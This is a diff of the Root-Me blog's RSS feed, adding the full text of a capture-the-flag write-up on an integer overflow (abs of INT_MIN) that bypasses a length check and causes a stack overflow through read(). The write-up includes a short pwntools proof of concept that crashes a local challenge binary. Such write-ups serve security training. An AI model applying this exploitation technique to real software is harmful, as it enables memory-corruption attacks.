@@ -1,8 +1,8 @@
 <rss xmlns:atom="http://www.w3.org/2005/Atom" version="2.0">
     <channel>
-        <title>integer overflow - Tag - Root-Me Blog</title>
+        <title>Integer Overflow - Tag - Root-Me Blog</title>
         <link>https://blog.root-me.org/tags/integer-overflow/</link>
-        <description>integer overflow - Tag - Root-Me Blog</description>
+        <description>Integer Overflow - Tag - Root-Me Blog</description>
         <generator>Hugo -- gohugo.io</generator><language>en</language><managingEditor>contact@root-me.org (Root-Me)</managingEditor>
             <webMaster>contact@root-me.org (Root-Me)</webMaster><lastBuildDate>Mon, 03 Feb 2025 00:00:00 &#43;0000</lastBuildDate><atom:link href="https://blog.root-me.org/tags/integer-overflow/" rel="self" type="application/rss+xml" /><item>
     <title>Code Snippet Serie - 05 - Integer Overflow &amp; Stack Overflow</title>
@@ -10,9 +10,47 @@
     <pubDate>Mon, 03 Feb 2025 00:00:00 &#43;0000</pubDate>
     <author>baguette</author>
     <guid>https://blog.root-me.org/posts/writeup_snippet_05/</guid>
-    <description><![CDATA[Challenge Description This challenge, authored by @baguette, involves exploiting an integer overflow vulnerability combined with a stack overflow, allowing arbitrary writes to the stack.
-Vulnerability Overview 🛑 Vulnerability: The vulnerability lies in the improper handling of integer values and the use of the read function, which allows writing arbitrary data to the stack.
-Exploitation Process 1. Triggering the Integer Overflow: When len is set to -2147483648 (minimum value of a signed 32-bit integer), the call to abs(len) results in an overflow.]]></description>
+    <description><![CDATA[<h2 id="challenge-description">Challenge Description</h2>
+<p></p>
+<p>This challenge, authored by <strong><a href="https://www.root-me.org/baguette" target="_blank" rel="noopener noreffer ">@baguette</a></strong>, involves exploiting an integer overflow vulnerability combined with a stack overflow, allowing arbitrary writes to the stack.</p>
+<h2 id="vulnerability-overview">Vulnerability Overview</h2>
+<p>🛑 <strong>Vulnerability</strong>: The vulnerability lies in the improper handling of integer values and the use of the <code>read</code> function, which allows writing arbitrary data to the stack.</p>
+<h2 id="exploitation-process">Exploitation Process</h2>
+<h3 id="1-triggering-the-integer-overflow">1. <strong>Triggering the Integer Overflow</strong>:</h3>
+<ul>
+<li>When <code>len</code> is set to <code>-2147483648</code> (minimum value of a signed 32-bit integer), the call to <code>abs(len)</code> results in an overflow. Instead of returning <code>2147483648</code> (which is out of range for <code>int</code>), it wraps around and remains <code>-2147483648</code>.</li>
+</ul>
+<h3 id="2-bypassing-the-length-check">2. <strong>Bypassing the Length Check</strong>:</h3>
+<ul>
+<li>The condition <code>if (len &gt; 64)</code> fails because <code>-2147483648</code> is interpreted as a negative value, bypassing the check.</li>
+</ul>
+<h3 id="3-exploiting-the-stack-overflow">3. <strong>Exploiting the Stack Overflow</strong>:</h3>
+<ul>
+<li>The <a href="https://linux.die.net/man/3/read" target="_blank" rel="noopener noreffer ">read</a> function interprets <code>len</code> as an unsigned value (<code>size_t nbyte</code>) when used as the third parameter:
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-c" data-lang="c"><span class="line"><span class="cl"><span class="cp">#include</span> <span class="cpf">&lt;unistd.h&gt;</span><span class="cp">
+</span></span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="kt">ssize_t</span> <span class="nf">pread</span><span class="p">(</span><span class="kt">int</span> <span class="n">fildes</span><span class="p">,</span> <span class="kt">void</span> <span class="o">*</span><span class="n">buf</span><span class="p">,</span> <span class="kt">size_t</span> <span class="n">nbyte</span><span class="p">,</span> <span class="kt">off_t</span> <span class="n">offset</span><span class="p">);</span>
+</span></span><span class="line"><span class="cl"><span class="kt">ssize_t</span> <span class="nf">read</span><span class="p">(</span><span class="kt">int</span> <span class="n">fildes</span><span class="p">,</span> <span class="kt">void</span> <span class="o">*</span><span class="n">buf</span><span class="p">,</span> <span class="kt">size_t</span> <span class="n">nbyte</span><span class="p">);</span>
+</span></span></code></pre></div>This allows writing up to <code>2147483648</code> bytes into the <code>buf</code> array, overflowing the stack and potentially overwriting critical data such as return addresses.</li>
+</ul>
+<h2 id="proof-of-concept">Proof Of Concept</h2>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-py" data-lang="py"><span class="line"><span class="cl"><span class="kn">from</span> <span class="nn">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">binary</span> <span class="o">=</span> <span class="s1">&#39;./my-challenge&#39;</span>
+</span></span><span class="line"><span class="cl"><span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">binary</span>
+</span></span><span class="line"><span class="cl"><span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="n">binary</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&#34;-2147483648&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&#34;Enter the length of your guess (max 64): &#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">payload</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&#34;A&#34;</span> <span class="o">*</span> <span class="mi">10000</span>
+</span></span><span class="line"><span class="cl"><span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s2">&#34;Enter your guess: &#34;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl"><span class="n">p</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">p</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span> <span class="c1"># SIGSEGV</span>
+</span></span></code></pre></div><h2 id="mitigation">Mitigation</h2>
+<p>🔒 To mitigate this vulnerability, the following measures can be taken:</p>]]></description>
 </item>
 </channel>
 </rss>
